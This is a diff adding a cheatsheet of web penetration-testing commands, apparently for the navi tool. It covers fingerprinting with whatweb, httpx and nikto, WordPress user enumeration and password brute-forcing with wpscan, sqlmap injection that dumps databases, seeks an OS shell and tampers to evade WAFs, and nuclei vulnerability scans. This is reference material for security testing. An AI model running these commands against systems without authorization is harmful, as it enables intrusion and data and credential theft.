@@ -1,0 +1,79 @@
+% web
+@ vars-common
+
+$ url: if [[ ! -z $url ]]; then echo $url; fi
+
+; ---- Fingerprinting ----
+
+# whatweb: identify technologies
+whatweb -a 3 <url>
+
+# httpx: probe + title + tech + status
+httpx -u <url> -title -tech-detect -status-code -web-server
+
+# whatweb: verbose, follow redirects
+whatweb -v -a 3 --follow-redirect=always <url>
+
+# nikto: quick vuln/misconfig scan
+nikto -h <url>
+
+# nikto: force SSL, tune to specific checks, save HTML report
+nikto -h <url> -ssl -Tuning 123489bc -Format htm -output nikto.html
+
+# nikto: through an upstream proxy (e.g. Burp)
+nikto -h <url> -useproxy http://127.0.0.1:8080
+
+; ---- CMS ----
+
+# wpscan: enumerate plugins, themes, users
+wpscan --url <url> --enumerate vp,vt,u --random-user-agent
+
+# wpscan: with API token for vuln data
+wpscan --url <url> --enumerate vp,vt,u --api-token <token>
+
+# wpscan: password attack against discovered users
+wpscan --url <url> --usernames users.txt --passwords <rockyou> --max-threads 10
+
+; ---- SQL injection ----
+
+# sqlmap: test a URL parameter
+sqlmap -u '<url>' --batch
+
+# sqlmap: deeper tests, target one parameter
+sqlmap -u '<url>' --batch --level 5 --risk 3 -p '<param>'
+
+# sqlmap: list databases
+sqlmap -u '<url>' --batch --dbs
+# sqlmap: list tables in a database
+sqlmap -u '<url>' --batch -D '<db>' --tables
+# sqlmap: dump a table
+sqlmap -u '<url>' --batch -D '<db>' -T '<table>' --dump
+
+# sqlmap: from a saved Burp request, dump
+sqlmap -r request.txt --batch --dump
+
+# sqlmap: POST data / inject a specific field with *
+sqlmap -u '<url>' --data='<params>' --batch
+
+# sqlmap: try for a shell (OS / SQL)
+sqlmap -u '<url>' --batch --os-shell
+
+# sqlmap: faster, read from / tamper for WAF
+sqlmap -u '<url>' --batch --threads 10 --tamper=space2comment
+
+# sqlmap: through proxychains/SOCKS
+sqlmap -u '<url>' --batch --proxy socks5://127.0.0.1:1080
+
+; ---- Templating / misc ----
+
+# nuclei: run default templates
+nuclei -u <url>
+
+# nuclei: only a severity
+nuclei -u <url> -severity critical,high
+
+# nuclei: specific templates/tags, rate-limited, save findings
+nuclei -u <url> -tags cve,exposure -rl 50 -o nuclei.txt
+
+# nuclei: scan many hosts from a file, update templates first
+nuclei -update-templates && nuclei -l <targets_file>
